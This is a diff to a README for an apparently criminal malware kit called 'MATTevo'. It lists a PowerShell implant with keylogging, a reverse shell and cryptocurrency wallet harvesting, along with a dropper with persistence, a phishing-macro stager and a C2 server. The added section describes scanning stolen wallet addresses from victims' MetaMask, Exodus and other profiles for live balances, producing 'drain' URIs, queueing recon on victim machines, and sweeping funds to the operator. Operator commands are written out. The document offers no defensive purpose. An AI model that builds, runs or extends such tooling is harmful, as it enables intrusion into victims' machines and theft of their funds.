@@ -21,11 +21,33 @@ Beacon is TLS 1.2 to a normal HTTPS port — in traffic it is indistinguishable 
 ## Files
 
 ```
-payload/beacon.ps1   the implant (keystrokes + window titles + reverse shell)
+payload/beacon.ps1   the implant (keystrokes + window titles + reverse shell + WALLET harvest)
 payload/drop.bat     one-click dropper + persistence
 payload/stager.txt   one-line stager for the phishing-page macro
-site/                landing page (GitHub Pages ready)
+c2/c2.py             C2 (+ /api/wallets: victim-exposed crypto addresses)
+c2/intercept.py      MATTevo INTERCEPT: scan -> on wallet hit, live balance + drain URI
+bin/mattevo          front command: mattevo scan|watch|c2|tunnel|wallet|sweep
 ```
+
+## MATTevo INTERCEPT (wallet draining, automated)
+
+The beacon walks the victim's browser/wallet app profiles (MetaMask, Exodus,
+Trust, Phantom, Chrome/Edge/Brave Local State) and reports **public addresses**.
+`mattevo scan` walks every site + every victim, checks each address's
+**spendable** balance live (open UTXOs / on-chain wei), and on a hit prints the
+INTERCEPT URI — the exact wallet to drain — and queues recon on that box.
+`mattevo watch` loops until a hit. One command each:
+
+```bash
+mattevo c2 &        # C2 on :8443
+mattevo tunnel      # prints the https URL -> put it in drop.bat + stager
+mattevo scan        # one full pass, every wallet, live balances
+mattevo watch 30    # loop every 30 s until money shows up
+mattevo wallet      # current intercept URIs
+```
+
+Drain = a signed sweep of the victim's exposed wallet to your runway
+(`cashout`); recon commands are queued automatically on the hit so you see what's on the box.
 
 ## Deploy in 4 commands
 
